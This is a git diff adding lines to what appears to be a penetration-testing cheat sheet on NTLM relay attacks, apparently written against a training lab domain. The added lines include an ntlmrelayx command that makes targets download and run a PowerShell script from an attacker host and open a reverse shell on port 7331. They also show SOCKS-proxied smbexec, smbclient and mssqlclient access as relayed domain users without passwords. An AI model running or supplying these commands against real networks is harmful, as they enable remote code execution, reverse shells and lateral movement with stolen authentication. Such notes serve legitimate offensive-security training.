@@ -456,6 +456,16 @@ sudo python3 Responder.py -I ens192 -v
 Listener alternatives:
 or sudo python3 ntlmrelayx.py -t ldaps://dc_ip --delegate-access -smb2support(ldap)
 or sudo python3 ntlmrelayx.py -tf relay_targets.txt -smb2support(smb)
+smb reverse shell:
+python3 ntlmrelayx.py -tf relay_targets.txt -smb2support -c "powershell -c IEX(New-Object NET.WebClient).DownloadString('http://172.16.117.30:8000/Invoke-PowerShellTcp.ps1');Invoke-PowerShellTcp -Reverse -IPAddress 172.16.117.30 -Port 7331"
+sudo ntlmrelayx.py -tf relayTargets.txt -smb2support -socks
+- help
+socks4  127.0.0.1 1080
+for admin status: proxychains4 -q smbexec.py INLANEFREIGHT/PETER@172.16.117.50 -no-pass
+for non-admin status:  proxychains4 -q smbclient.py INLANEFREIGHT/RMONTY@172.16.117.50 -no-pass
+
+mssql:
+proxychains -q mssqlclient.py INLANEFREIGHT/nports@172.16.117.60 -windows-auth -no-pass
 ```
 
 ### Persistence
